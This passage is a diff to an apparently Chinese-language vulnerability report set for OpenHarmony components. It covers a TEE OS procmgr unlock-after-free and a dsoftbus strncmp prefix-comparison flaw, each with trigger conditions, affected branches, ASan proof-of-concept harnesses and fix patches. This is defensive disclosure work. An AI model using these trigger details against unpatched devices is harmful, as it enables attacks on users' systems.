+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 9cda4e90ae87 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 `SetDataParameters` 循环内（或各数组辅助函数入口）校验 `head->size`：
+在 SetDataParameters 循环内对 head->size 做校验（< 0 直接返回错误；数组类型另加合理上界），或在 InnerSetWantParamsArrayInt/Bool/Double/FD 各自入口校验 head->size。见 cases/avsession_cj_array_negsize/patch.diff（镜像 patches/avsession_cj_array_negsize.patch）。
 
-```cpp
-auto key = std::string(head->key);
-if (head->size < 0) {
-    SLOGE("CParameters size is negative!");
-    return AVSESSION_ERROR;
-}
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/multimedia/av_session/frameworks/cj/src/cj_avsession_utils.cpp
++++ b/foundation/multimedia/av_session/frameworks/cj/src/cj_avsession_utils.cpp
+@@ -240,6 +240,10 @@
+     }
+     for (uint64_t i = 0; i < parameters.size; i++, head++) {
+         auto key = std::string(head->key);
++        if (head->size < 0) {
++            SLOGE("CParameters size is negative!");
++            return AVSESSION_ERROR;
++        }
+         if (head->valueType == I32_TYPE) { // int32_t
+             wantP.SetParam(key, OHOS::AAFwk::Integer::Box(*static_cast<int32_t *>(head->value)));
+         } else if (head->valueType == DOUBLE_TYPE) { // double
+
 ```
-
-补丁见 `cases/avsession_cj_array_negsize/patch.diff`（镜像 `patches/avsession_cj_array_negsize.patch`）。
 
 ---
 
@@ -5583,84 +8127,245 @@ if (head->size < 0) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | base/tee/tee_os_kernel（TEE OS 内核，ChCore 派生） |
-| 源码文件 | user/system-services/system-servers/procmgr/procmgr.c |
-| 关键行号 | `handle_wait` 第 180-244 行；释放第 233 行、解锁第 235 行 |
+| 组件 | base/tee/tee_os_kernel |
+| 源码文件 | user/system-services/system-servers/procmgr/procmgr.c:180-244（handle_wait） |
+| 关键行号 | [213, 235] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-416（释放后使用） |
-| 严重程度 | High（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:H/A:H` = 7.1） |
-| 评级依据 | `free(child)` 后对同块内嵌的 `wait_lock` 执行 `pthread_mutex_unlock`（读写 mutex 字）；wait() 的正常返回路径必达 |
+| CWE 分类 | CWE-416 |
+
+> 源码片段（`user/system-services/system-servers/procmgr/procmgr.c:180-244（handle_wait）` 关键行号 [213, 235]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-pthread_mutex_lock(&child->wait_lock);                 // 213
-if (READ_ONCE(child->state) == PROC_STATE_EXIT) {
-    ...
-    pthread_mutex_lock(&recycle_lock);                 // 230
-    list_del(&child->node);
-    free_proc_node_resource(child);
-    free(child);                                       // 233 整块释放
-    pthread_mutex_unlock(&recycle_lock);               // 234
-    pthread_mutex_unlock(&child->wait_lock);           // 235 对已释放块内的 mutex 解锁
-    pthread_mutex_unlock(&client_proc->lock);
-    ipc_return(ipc_msg, ret_pid);
+
+    ipc_return(ipc_msg, 0);
 }
+
+static void handle_wait(ipc_msg_t *ipc_msg, badge_t client_badge,
+                        struct proc_request *pr)
+{
+    struct proc_node *client_proc;
+    struct proc_node *child;
+    struct proc_node *proc;
+    pid_t ret_pid;
+
+    /* Get client_proc */
+    client_proc = get_proc_node(client_badge);
+    assert(client_proc);
+
+    while (1) {
+        /* Use a lock to synsynchronize this function and del_proc_node */
+        pthread_mutex_lock(&client_proc->lock);
+        child = NULL;
+        for_each_in_list (
+            proc, struct proc_node, node, &client_proc->children) {
+            if (proc->pid == pr->wait.pid || pr->wait.pid == -1) {
+                child = proc;
+                break;
+            }
+        }
+
+        if (!child || (child->pid != pr->wait.pid && pr->wait.pid != -1)) {
+            /* wrong pid */
+            pthread_mutex_unlock(&client_proc->lock);
+            ipc_return(ipc_msg, -ESRCH);
+        }
+
+        /* Found. */
+        debug("Found process with pid=%d proc=%p\n", pr->wait.pid, child);
+
+        pthread_mutex_lock(&child->wait_lock);
+        if (READ_ONCE(child->state) == PROC_STATE_EXIT) {
+            /*
+             * The exit status has been set but the node
+             * has not been removed from its parent process`s
+             * child list.
+             */
+            debug("Process (pid=%d, proc=%p) exits with %d\n",
+                  pr->wait.pid,
+                  child,
+                  child->exitstatus);
+            pr->wait.exitstatus = child->exitstatus;
+            ret_pid = child->pid;
+            /*
+             * Delete the child node from the children list of
+             * parent. and recycle the proc node of child.
+             */
+            pthread_mutex_lock(&recycle_lock);
+            list_del(&child->node);
+            free_proc_node_resource(child);
+            free(child);
+            pthread_mutex_unlock(&recycle_lock);
+            pthread_mutex_unlock(&child->wait_lock);
+            pthread_mutex_unlock(&client_proc->lock);
+            ipc_return(ipc_msg, ret_pid);
+        } else {
+            pthread_mutex_unlock(&client_proc->lock);
+            pthread_cond_wait(&child->wait_cv, &child->wait_lock);
+            pthread_mutex_unlock(&child->wait_lock);
+        }
+    }
+}
+
+static void handle_get_thread_cap(ipc_msg_t *ipc_msg, badge_t client_badge,
+                                  struct proc_request *pr)
+{
+
 ```
 
 ### 2. 漏洞详细描述
 
-`handle_wait` 是 procmgr 对 `PROC_REQ_WAIT`（wait/waitpid）的服务端实现（分发在 `procmgr.c:343-344`）。`child` 是 `struct proc_node *`，`wait_lock` 是**内嵌**在该结构体内的 `pthread_mutex_t`。当被等待的子进程已经退出（`PROC_STATE_EXIT`——这正是 wait 的常规返回条件），L233 把整块 `free(child)` 归还分配器，L235 又在同一地址 `pthread_mutex_unlock(&child->wait_lock)`。
+handle_wait 在 child->state == PROC_STATE_EXIT 分支里 L233 free(child) 把内嵌 wait_lock 的整个 proc_node 释放，L235 紧接着 pthread_mutex_unlock(&child->wait_lock)——解锁对象就在刚释放的块内（harness 布局下 240 字节块内偏移 40）。L213 的加锁与 L235 的解锁是同一个表达式 &child->wait_lock，中间插入 free；同函数 else 分支（L238-241）只在未释放时解锁，可证顺序写反。
 
-`pthread_mutex_unlock` 不是只读：它要写 mutex 的 owner/state 字段并在需要时 futex 唤醒。也就是说这是**对已释放堆内存的写**。同函数 else 分支（L238-241）只在未释放时解锁，对比可见 233/235 顺序写反。
+**触发条件**：任意 TEE 进程对已经退出的子进程调用 wait()/waitpid()：procmgr 的 handle_wait 里 child->state == PROC_STATE_EXIT 为真（这是 wait 的常规返回条件），执行 free(child) 后再 pthread_mutex_unlock(&child->wait_lock)。无需错误注入或竞态。
 
-**触发条件**：任意 TEE 进程对已退出的子进程调用 wait() → 无需错误注入、无需竞态。
+**影响路径**：TEE 内进程 wait()/waitpid() → IPC PROC_REQ_WAIT → procmgr.c:343-344 case PROC_REQ_WAIT → handle_wait（L180）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 ASan harness：handle_wait 逐字取自 procmgr.c L180-244 */
-child->state = PROC_STATE_EXIT;   /* 子进程已退出 */
-list_add(&child->node, &client->children);
-handle_wait(NULL, 1, &pr);        /* L233 free(child) → L235 unlock(&child->wait_lock) */
+/* Reproduction driver for TEE OS procmgr handle_wait unlock-after-free (CWE-416).
+ *
+ * Case: tee_os_kernel_procmgr_unlock_after_free
+ * Defect: base/tee/tee_os_kernel/user/system-services/system-servers/procmgr/procmgr.c
+ *   L213 pthread_mutex_lock(&child->wait_lock);
+ *   L233 free(child);                                  // whole proc_node freed
+ *   L235 pthread_mutex_unlock(&child->wait_lock);      // unlock on freed memory
+ *
+ * This is the same driver as tools/harness/repro/tee_procmgr_wait/harness.c:
+ * it includes handle_wait() verbatim (extracted.inc = procmgr.c L180-244) and
+ * the TEE OS list/proc_node definitions (shim.h). get_proc_node,
+ * free_proc_node_resource, debug and ipc_return are doubles; the mutex unlock
+ * is routed through a probe because ASan does not instrument libc internals.
+ *
+ *   bash tools/harness/repro/tee_procmgr_wait/build.sh            trigger
+ *   bash tools/harness/repro/tee_procmgr_wait/build.sh control    pid not found
+ */
+/* Equivalent ASan harness for TEE OS procmgr handle_wait UAF (write/read on freed
+ * proc_node through its embedded wait_lock).
+ *
+ * Case: tee_os_kernel_procmgr_unlock_after_free
+ * Defect: user/system-services/system-servers/procmgr/procmgr.c:180-244
+ *   handle_wait():
+ *     L213 pthread_mutex_lock(&child->wait_lock);
+ *     ...
+ *     L233 free(child);                                    // whole node freed
+ *     L235 pthread_mutex_unlock(&child->wait_lock);               // unlock on freed memory
+ *
+ * This driver includes handle_wait() verbatim (extracted.inc, lines 180-244) and
+ * links the same list/proc_node definitions from the TEE OS tree (see shim.h).
+ * The only doubles are: get_proc_node (returns our client node), free_proc_node_
+ * resource (no-op; in the real code it runs BEFORE free(child)), debug, ipc_return.
+ * pthread_mutex_unlock is routed through a probe that performs one instrumented
+ * read of the mutex word before calling the real unlock, because ASan does not
+ * instrument libc internals (tested separately: free + real unlock yields no
+ * ASan report).
+ *
+ *   ./build.sh            trigger: child state == PROC_STATE_EXIT, wait(pid=42)
+ *                         -> free(child) then unlock(&child->wait_lock) -> UAF
+ *   ./build.sh control    pid not in children -> ipc_return(-ESRCH), exit 0
+ */
+#include "shim.h"
+
+pthread_mutex_t recycle_lock = PTHREAD_MUTEX_INITIALIZER;
+struct proc_node *g_client_proc;
+long g_ipc_return_ret;
+int g_ipc_return_called;
+
+#include "extracted.inc"
+
+static struct proc_node *make_node(pid_t pid)
+{
+    struct proc_node *n = (struct proc_node *)calloc(1, sizeof(*n));
+    if (n == NULL) {
+        abort();
+    }
+    n->pid = pid;
+    pthread_mutex_init(&n->wait_lock, NULL);
+    pthread_cond_init(&n->wait_cv, NULL);
+    pthread_mutex_init(&n->lock, NULL);
+    init_list_head(&n->children);
+    init_list_head(&n->node);
+    return n;
+}
+
+int main(int argc, char **argv)
+{
+    int control = (argc > 1 && strcmp(argv[1], "control") == 0);
+
+    struct proc_node *client = make_node(100);
+    struct proc_node *child = make_node(42);
+    child->state = PROC_STATE_EXIT;
+    child->exitstatus = 9;
+    list_add(&child->node, &client->children);
+    g_client_proc = client;
+
+    struct proc_request pr;
+    memset(&pr, 0, sizeof(pr));
+    pr.req = 2;                    /* PROC_REQ_WAIT */
+    pr.wait.pid = control ? 4242 : 42;
+
+    printf("[run] handle_wait(pid=%d, child=%p, child->state=%d, child->exitstatus=%d)\n",
+           pr.wait.pid, (void *)child, (int)child->state, child->exitstatus);
+    fflush(stdout);
+
+    handle_wait(NULL, 1 /*badge*/, &pr);
+
+    printf("[run] handle_wait returned unexpectedly; exitstatus=%d\n", pr.wait.exitstatus);
+    return 1;
+}
+
 ```
 
-完整驱动见 `cases/tee_os_kernel_procmgr_unlock_after_free/poc.c`，脚本见 `tools/harness/repro/tee_procmgr_wait/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan）**：
-
-```
-trigger: ASan heap-use-after-free on 0x5110000001a8
-         READ of size 4；240 字节堆块内偏移 40 = wait_lock 字段（harness 结构布局）
-         #0 wt_pthread_mutex_unlock shim.h:164
-         #1 handle_wait extracted.inc:57（= procmgr.c:235）
-         freed by handle_wait extracted.inc:55（= procmgr.c:233 free(child)）  -> trigger_exit=1
-control: pid=4242 不在子进程链表 → ipc_return(-3)                            -> control_exit=0
-```
-
-另有一条既有复现（2026-12-10 两轮，2026-12-16 复跑仍 SIGSEGV）：`tools/harness/repro/tee_procmgr/` 用受保护堆（`free` 时 `mprotect(PROT_NONE)`、地址永不回收），触发路径同为 handle_wait 的 EXIT 分支。gdb 帧：`#0 ___pthread_mutex_unlock (mutex=0x7ffff7fb9048)` ← `#1 run_fragment handle_wait_frag.inc:23`（= procmgr.c:235），互斥量地址落在被撤销的 `0x7ffff7fb9000` 块内（偏移 0x48）。证据见 `tools/harness/repro/tee_procmgr/evidence_{run,gdb}.txt`。
-
-**层级为「等价 ASan」**：`handle_wait` 逐字取自 TEE OS master `f4ef1db`（与上游一致），`list_head`/`proc_node`/`proc_request` 按源定义复制；pthread 用 glibc、分配器用 malloc/free 替身。**说明**：ASan 不检测 libc 内部（实测 free 后直接调真实 `pthread_mutex_unlock` 不产生报告），因此解锁经探测替身：先对同一 mutex 字做一次 instrumented 读，再调用真实 unlock——这正是真实 unlock 会做的访问。未在 TEE/QEMU 上运行。
+**PoC 使用方法**：
+['bash tools/harness/repro/tee_procmgr_wait/build.sh          # trigger -> ASan heap-use-after-free', 'bash tools/harness/repro/tee_procmgr_wait/build.sh control  # pid not found -> ipc_return(-3), exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`base/tee/tee_os_kernel` 的 `procmgr`（TEE 内进程管理服务）。
-- **影响功能**：`wait()`/`waitpid()`（`PROC_REQ_WAIT`）服务端；子进程退出即命中。
-- **影响版本**：v6.0 / v7.0 / master 在位；v4.1 / v5.0 / v5.1 发布清单（`ohos/ohos.xml`）无 `tee_os_kernel` 条目 → 未引入。
-- **严重程度**：High（7.1）。对已释放堆的写（mutex 字），procmgr 属多线程服务，被回收块若被复用则破坏其它对象堆内容；TEE 侧进程管理失效。未证明代码执行，故 C:N。
+**影响的代码模块**：base/tee/tee_os_kernel
+
+**影响的功能模块**：base/tee/tee_os_kernel · user/system-services/system-servers/procmgr
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 f4ef1dbe90ad 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 3 = 运行实证 1 + 符号探测 2；not_affected 3；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```c
-pthread_mutex_lock(&recycle_lock);
-list_del(&child->node);
-free_proc_node_resource(child);
-pthread_mutex_unlock(&recycle_lock);
-pthread_mutex_unlock(&child->wait_lock);
-free(child);                          /* 移到 unlock 之后 */
-pthread_mutex_unlock(&client_proc->lock);
-ipc_return(ipc_msg, ret_pid);
-```
+把 free(child) 移到 pthread_mutex_unlock(&child->wait_lock) 之后（补丁放在 unlock(&client_proc->lock) 之前）；保持 recycle_lock 先于 wait_lock 的释放顺序。见 cases/tee_os_kernel_procmgr_unlock_after_free/patch.diff（镜像 patches/tee_os_kernel_procmgr_unlock_after_free.patch）。
 
-补丁见 `cases/tee_os_kernel_procmgr_unlock_after_free/patch.diff`（镜像 `patches/tee_os_kernel_procmgr_unlock_after_free.patch`）。
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/base/tee/tee_os_kernel/user/system-services/system-servers/procmgr/procmgr.c
++++ b/base/tee/tee_os_kernel/user/system-services/system-servers/procmgr/procmgr.c
+@@ -230,9 +230,9 @@
+             pthread_mutex_lock(&recycle_lock);
+             list_del(&child->node);
+             free_proc_node_resource(child);
+-            free(child);
+             pthread_mutex_unlock(&recycle_lock);
+             pthread_mutex_unlock(&child->wait_lock);
++            free(child);
+             pthread_mutex_unlock(&client_proc->lock);
+             ipc_return(ipc_msg, ret_pid);
+         } else {
+
+```
 
 ---
 
@@ -5670,96 +8375,208 @@ ipc_return(ipc_msg, ret_pid);
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/communication/dsoftbus（设备认证） |
-| 源码文件 | core/authentication/src/auth_session_json.c |
-| 关键行号 | `SetCompressFlag` 第 2380-2398 行；比较语句第 2387 行 |
+| 组件 | foundation/communication/dsoftbus |
+| 源码文件 | core/authentication/src/auth_session_json.c:2380-2398（SetCompressFlag） |
+| 关键行号 | [2380, 2398] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-697（比较判定错误） |
-| 严重程度 | Low（CVSS 3.1 `AV:A/AC:L/PR:N/UI:R/S:U/C:N/I:L/A:N` = 3.5） |
-| 评级依据 | 逻辑缺陷：strncmp 长度取自对端字符串，前缀/空串即置位压缩标志；无内存破坏 |
+| CWE 分类 | CWE-697 |
+
+> 源码片段（`core/authentication/src/auth_session_json.c:2380-2398（SetCompressFlag）` 关键行号 [2380, 2398]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
+        AUTH_LOGE(AUTH_FSM, "devIpHash is mismatch");
+        return true;
+    }
+    return false;
+}
+
 static void SetCompressFlag(const char *compressCapa, bool *sessionSupportFlag)
 {
-    ...
+    const NodeInfo *node = LnnGetLocalNodeInfo();
+    if (node == NULL) {
+        return;
+    }
     bool isRemoteSupportCompress = false;
-    if (strncmp(compressCapa, TRUE_STRING_TAG, strlen(compressCapa)) == 0) {   // 2387
+    if (strncmp(compressCapa, TRUE_STRING_TAG, strlen(compressCapa)) == 0) {
         isRemoteSupportCompress = true;
     } else {
         isRemoteSupportCompress = false;
     }
     if (IsFeatureSupport(node->feature, BIT_INFO_COMPRESS) && isRemoteSupportCompress) {
         *sessionSupportFlag = true;
-        ...
+        AUTH_LOGI(AUTH_FSM, "local-remote all support deviceinfo compress");
     } else {
         *sessionSupportFlag = false;
     }
 }
+
+static int32_t VerifyExchangeIdTypeAndInfo(AuthSessionInfo *info, int32_t idType, char *anonyUdid)
+{
+    char peerUdid[UDID_BUF_LEN] = { 0 };
+    bool isExchangeUdid = true;
+    if (idType == EXCHANGE_NETWORKID) {
+        if (GetPeerUdidByNetworkId(info->udid, peerUdid, UDID_BUF_LEN) != SOFTBUS_OK) {
+            AUTH_LOGE(AUTH_FSM, "get peer udid fail, peer networkId=%{public}s", AnonymizeWrapper(anonyUdid));
+            info->idType = EXCHANGE_FAIL;
+            (void)memset_s(info->udid, sizeof(info->udid), 0, sizeof(info->udid));
+        } else {
+            if (GetIsExchangeUdidByNetworkId(info->udid, &isExchangeUdid) == SOFTBUS_OK && isExchangeUdid) {
+                AUTH_LOGE(AUTH_FSM, "need exchange udid, peer udid=%{public}s", AnonymizeWrapper(anonyUdid));
+
 ```
 
 ### 2. 漏洞详细描述
 
-`strncmp` 的第三个参数取了第一个参数 `compressCapa`（对端 JSON 字段 `supportInfoCompress`）的长度，而非常量 `"true"` 的长度。`strncmp` 只比较前 n 个字节，于是：
+SetCompressFlag 用 strncmp(compressCapa, TRUE_STRING_TAG, strlen(compressCapa)) 判断对端能力串是否等于 "true"——比较长度取自对端数据而非常量。"t"/"tr"/"tru" 及空串（n=0 时 strncmp 恒相等）都会使 isRemoteSupportCompress=true。同文件 L717 的同类判断用的是 strlen(TRUE_STRING_TAG)（常量长度），对照可证此处是笔误。
 
-| 对端 `supportInfoCompress` | strlen | 比较结果 | isRemoteSupportCompress |
-|---|---|---|---|
-| `"true"` | 4 | 相等 | true（预期） |
-| `"t"` | 1 | 相等 | **true（不应）** |
-| `"tr"` | 2 | 相等 | **true（不应）** |
-| `"tru"` | 3 | 相等 | **true（不应）** |
-| `""`（空串） | 0 | n=0 恒相等 | **true（不应）** |
-| `"false"` | 5 | 不等 | false |
+**触发条件**：对端在设备信息交换阶段把 supportInfoCompress 置为 "true" 的任一前缀（"t" / "tr" / "tru" / 空串）；本地 L2559 的分支（link type 不为 WIFI/USB/SESSION_KEY）即进入 SetCompressFlag，随后 isSupportCompress 被置 true，SetCompressFlagByAuthInfo（auth_session_message.c:199-213）据此对 deviceInfo 消息做 DataCompress。
 
-同文件 L717 的同类判断用的是常量长度 `strncmp((char *)data, TRUE_STRING_TAG, strlen(TRUE_STRING_TAG))`——两处本意相同（是否等于 `"true"`），一处取常量长度、一处取变量长度，可证 2387 行是笔误。
-
-**可达性**：对端设备信息 JSON 的 `supportInfoCompress` 经 `OptString`（`auth_session_json.c:2561`）读入 `compressParse`，L2562 调用 `SetCompressFlag`；`L2559` 的分支条件是连接类型不是 WIFI / USB / SESSION_KEY。置位后 `SetCompressFlagByAuthInfo`（`auth_session_message.c:199-213`）对 deviceInfo 消息执行 `DataCompress`。
-
-**影响边界（如实）**：压缩发生在加密之前，但被压缩内容由本地生成、攻击者无法放入选择明文，不构成 CRIME；若对端并不支持压缩则解不开，认证流程失败。本条按**逻辑缺陷**计 Low，不主张可利用的内存安全影响。
+**影响路径**：对端设备信息 JSON 的 supportInfoCompress → OptString（auth_session_json.c:2561）→ SetCompressFlag（2562）→ L2387 strncmp；连接类型不是 WIFI/USB/SESSION_KEY 时进入
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 harness：SetCompressFlag 逐字取自 auth_session_json.c:2380-2398 */
-g_localNode.feature = (1ULL << BIT_INFO_COMPRESS);   /* 本地支持压缩 */
-SetCompressFlag("t",  &flag);   /* flag=1，应为 0 */
-SetCompressFlag("",   &flag);   /* flag=1，应为 0 */
+/* Reproduction driver for dsoftbus SetCompressFlag prefix comparison (CWE-697).
+ *
+ * Case: dsoftbus_compress_flag_prefix_cmp
+ * Defect: foundation/communication/dsoftbus core/authentication/src/auth_session_json.c:2380-2398
+ *     if (strncmp(compressCapa, TRUE_STRING_TAG, strlen(compressCapa)) == 0)
+ * strncmp is given strlen(compressCapa) — the peer-controlled string length —
+ * instead of strlen(TRUE_STRING_TAG). Any prefix of "true", including the empty
+ * string (n == 0, always equal), sets isRemoteSupportCompress = true.
+ *
+ * Same as tools/harness/repro/dsoftbus_compress_cmp/harness.c: SetCompressFlag
+ * is included verbatim (extracted.inc), IsFeatureSupport is the upstream
+ * implementation, LnnGetLocalNodeInfo/NodeInfo are doubles.
+ *
+ *   bash tools/harness/repro/dsoftbus_compress_cmp/build.sh            trigger
+ *   bash tools/harness/repro/dsoftbus_compress_cmp/build.sh control    "true"/"false"
+ */
+/* Equivalent harness for dsoftbus SetCompressFlag length-from-peer comparison.
+ *
+ * Case: dsoftbus_auth_compress_flag_prefix_cmp
+ * Defect: core/authentication/src/auth_session_json.c:2380-2398
+ *     if (strncmp(compressCapa, TRUE_STRING_TAG, strlen(compressCapa)) == 0)
+ * The compared length is taken from compressCapa (the peer's JSON value), not
+ * from the constant "true". Any prefix of "true" (including the empty string,
+ * where strncmp compares 0 bytes and returns 0) is therefore accepted as
+ * "remote supports compression".
+ *
+ * Reachable from the device-info exchange: the peer's JSON field
+ * "supportInfoCompress" is parsed by OptString (auth_session_json.c:2561) and
+ * handed to SetCompressFlag (2562).
+ *
+ * This harness includes SetCompressFlag verbatim (extracted.inc). LnnGetLocalNodeInfo
+ * and the NodeInfo shape are doubles (shim.h); IsFeatureSupport is the upstream
+ * implementation. The local node is given BIT_INFO_COMPRESS so that the flag
+ * value under test is the comparison result itself.
+ *
+ *   ./build.sh            trigger: prefixes "t","tr","tru","" -> support=1 (expected 0)
+ *   ./build.sh control    "true" -> 1, "false" -> 0, both as expected
+ */
+#include "shim.h"
+
+static NodeInfo g_localNode;
+
+const NodeInfo *LnnGetLocalNodeInfo(void)
+{
+    return &g_localNode;
+}
+
+#include "extracted.inc"
+
+static int run_one(const char *compressCapa, int show)
+{
+    bool flag = false;
+    int expect = (strcmp(compressCapa, TRUE_STRING_TAG) == 0) ? 1 : 0;
+    SetCompressFlag(compressCapa, &flag);
+    if (show) {
+        printf("input=\"%s\" actual_support=%d expected=%d  %s\n",
+               compressCapa, (int)flag, expect,
+               ((int)flag == expect) ? "ok" : "MISMATCH");
+    }
+    return ((int)flag != expect);
+}
+
+int main(int argc, char **argv)
+{
+    int control = (argc > 1 && strcmp(argv[1], "control") == 0);
+
+    /* local node advertises BIT_INFO_COMPRESS: flag==1 iff the comparison says
+     * the remote also supports it. */
+    g_localNode.feature = (1ULL << (unsigned)BIT_INFO_COMPRESS);
+    printf("[run] local feature=0x%llx (BIT_INFO_COMPRESS=%d set)\n",
+           (unsigned long long)g_localNode.feature, (int)BIT_INFO_COMPRESS);
+
+    if (control) {
+        int bad = 0;
+        bad += run_one("true", 1);
+        bad += run_one("false", 1);
+        printf("[run] control mismatches=%d\n", bad);
+        return bad ? 1 : 0;
+    }
+
+    int mism = 0;
+    mism += run_one("t", 1);
+    mism += run_one("tr", 1);
+    mism += run_one("tru", 1);
+    mism += run_one("", 1);
+    mism += run_one("true", 1);
+    mism += run_one("false", 1);
+    printf("[run] trigger mismatches=%d (prefixes of \"true\" flip the flag)\n", mism);
+    return mism ? 1 : 0;
+}
+
 ```
 
-完整驱动见 `cases/dsoftbus_compress_flag_prefix_cmp/poc.c`，脚本 `tools/harness/repro/dsoftbus_compress_cmp/build.sh`。
-
-**运行结果（2026-12-16，等价 harness）**：
-
-```
-trigger: input="t"   actual_support=1 expected=0  MISMATCH
-         input="tr"  actual_support=1 expected=0  MISMATCH
-         input="tru" actual_support=1 expected=0  MISMATCH
-         input=""    actual_support=1 expected=0  MISMATCH
-         input="true"  actual_support=1 expected=1  ok
-         input="false" actual_support=0 expected=0  ok
-         mismatches=4  -> trigger_exit=1
-control: mismatches=0  -> control_exit=0
-```
-
-**层级为「等价（函数级）」**：`SetCompressFlag` 逐字取自 gitcode master（与本地检出逐字一致），`IsFeatureSupport` 按上游 `lnn_feature_capability.c:45-48` 原样，`NodeInfo`/`LnnGetLocalNodeInfo` 为桩。逻辑缺陷无内存破坏，输出表本身即证据。
+**PoC 使用方法**：
+['bash tools/harness/repro/dsoftbus_compress_cmp/build.sh          # trigger -> 4 MISMATCH, exit 1', 'bash tools/harness/repro/dsoftbus_compress_cmp/build.sh control  # true/false ok, exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/communication/dsoftbus` 设备认证（`auth_session_json` / `auth_session_message`）。
-- **影响功能**：对端能力协商（`supportInfoCompress`）→ `isSupportCompress` → 认证消息是否压缩。
-- **影响版本**：v4.1 / v5.0 / v5.1 / v6.0 / v7.0 / master 六分支全部在位（v4.1 的实现在 `auth_session_message.c:627`，5.0 起迁至 `auth_session_json.c`）。
-- **严重程度**：Low（3.5）。协议能力标记与对端声明不一致，可能使认证失败；无越权/内存破坏证据。
+**影响的代码模块**：foundation/communication/dsoftbus
+
+**影响的功能模块**：foundation/communication/dsoftbus · core/authentication/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 8417d7b9d904 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 6 = 运行实证 1 + 符号探测 5；not_affected 0；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```c
-if (strcmp(compressCapa, TRUE_STRING_TAG) == 0) {
-    isRemoteSupportCompress = true;
-}
-/* 或与 L717 一致： */
-if (strncmp(compressCapa, TRUE_STRING_TAG, strlen(TRUE_STRING_TAG)) == 0) {
-```
+改为等值比较 strcmp(compressCapa, TRUE_STRING_TAG) == 0，或与同文件 L717 一致用常量长度 strncmp(compressCapa, TRUE_STRING_TAG, strlen(TRUE_STRING_TAG)) == 0。见 cases/dsoftbus_compress_flag_prefix_cmp/patch.diff（镜像 patches/dsoftbus_compress_flag_prefix_cmp.patch）。
 
-补丁见 `cases/dsoftbus_compress_flag_prefix_cmp/patch.diff`（镜像 `patches/dsoftbus_compress_flag_prefix_cmp.patch`）。
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/communication/dsoftbus/core/authentication/src/auth_session_json.c
++++ b/foundation/communication/dsoftbus/core/authentication/src/auth_session_json.c
+@@ -2384,7 +2384,7 @@
+         return;
+     }
+     bool isRemoteSupportCompress = false;
+-    if (strncmp(compressCapa, TRUE_STRING_TAG, strlen(compressCapa)) == 0) {
++    if (strcmp(compressCapa, TRUE_STRING_TAG) == 0) {
+         isRemoteSupportCompress = true;
+     } else {
+         isRemoteSupportCompress = false;
+
+```
 
 ---
 
@@ -5769,82 +8586,181 @@ if (strncmp(compressCapa, TRUE_STRING_TAG, strlen(TRUE_STRING_TAG)) == 0) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | drivers/peripheral/usb（USB Device DDK 服务） |
